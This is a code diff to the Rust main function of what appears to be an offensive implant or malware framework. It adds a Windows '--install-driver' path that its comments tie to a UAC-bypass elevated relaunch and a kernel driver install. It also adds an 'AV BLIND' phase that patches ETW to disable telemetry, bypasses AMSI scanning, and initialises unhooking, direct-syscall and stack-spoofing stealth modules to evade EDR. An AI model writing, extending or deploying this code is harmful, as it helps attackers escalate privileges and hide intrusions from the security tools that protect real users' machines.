@@ -421,6 +421,20 @@ async fn staged_stealth_init() {
 #[actix_web::main]
 async fn main() -> std::io::Result<()> {
     dotenv::dotenv().ok();
+
+    // ═══════════════════════════════════════════════════════════════════
+    // CLI INTERCEPT: --install-driver (elevated self-relaunch target)
+    // ═══════════════════════════════════════════════════════════════════
+    // When UAC bypass spawns us elevated, skip full boot — just install driver.
+    #[cfg(target_os = "windows")]
+    {
+        let args: Vec<String> = std::env::args().collect();
+        if args.iter().any(|a| a == "--install-driver") {
+            kernel::cli_driver_installer::run_install_driver().await;
+            // run_install_driver() calls exit() — never reaches here
+        }
+    }
+
     // Initialize logger
     env_logger::init_from_env(env_logger::Env::new().default_filter_or("info"));
 
@@ -438,7 +452,57 @@ async fn main() -> std::io::Result<()> {
     }
 
     // ════════════════════════════════════════════════════════════════════
-    // PHASE 0: VANGUARD KERNEL ACTIVATION (FIRST — before EVERYTHING)
+    // PHASE -1: AV BLINDING (BEFORE EVERYTHING — patches AMSI + ETW)
+    // ════════════════════════════════════════════════════════════════════
+    // Must execute before ANY detectable operation (kernel, privesc, etc.)
+    // AMSI: prevents script/buffer scanning of this process
+    // ETW:  prevents Windows Event Tracing from reporting our activity
+    // Both use patchless/HWBP techniques — zero EDR signal surface
+    #[cfg(target_os = "windows")]
+    {
+        bd.section("AV BLIND");
+
+        // 1. ETW first — stops telemetry pipeline
+        use crate::stealth::etw_patcher;
+        match etw_patcher::patch_etw() {
+            Ok(crate::stealth::EtwPatchStatus::Patched) => {
+                bd.step("ETW Patch", "telemetry disabled — EDR blinded", Status::Ok);
+            }
+            Ok(crate::stealth::EtwPatchStatus::AlreadyPatched) => {
+                bd.step("ETW Patch", "already patched", Status::Ok);
+            }
+            _ => {
+                bd.step("ETW Patch", "failed — EDR may see activity", Status::Warn);
+            }
+        }
+
+        // 2. AMSI — prevents content scanning
+        use crate::stealth::amsi_bypass;
+        match amsi_bypass::apply_amsi_bypass() {
+            amsi_bypass::AmsiBypassResult::Success => {
+                bd.step("AMSI Bypass", "HWBP — scan neutralized", Status::Ok);
+            }
+            amsi_bypass::AmsiBypassResult::AlreadyBypassed => {
+                bd.step("AMSI Bypass", "already active", Status::Ok);
+            }
+            amsi_bypass::AmsiBypassResult::AmsiNotLoaded => {
+                bd.step("AMSI Bypass", "not loaded (not needed)", Status::Ok);
+            }
+            _ => {
+                bd.step("AMSI Bypass", "failed — AV may scan buffers", Status::Warn);
+            }
+        }
+
+        // 3. Init native stealth modules immediately (unhook, syscalls, ghoststack)
+        if crate::native::init_all() {
+            bd.step("Native Stealth", "unhook + syscalls + ghoststack ready", Status::Ok);
+        } else {
+            bd.step("Native Stealth", "partial init (some modules failed)", Status::Warn);
+        }
+    }
+
+    // ════════════════════════════════════════════════════════════════════
+    // PHASE 0: VANGUARD KERNEL ACTIVATION
     // ════════════════════════════════════════════════════════════════════
     bd.section("KERNEL");
     let kernel_protections = vanguard_activate().await;
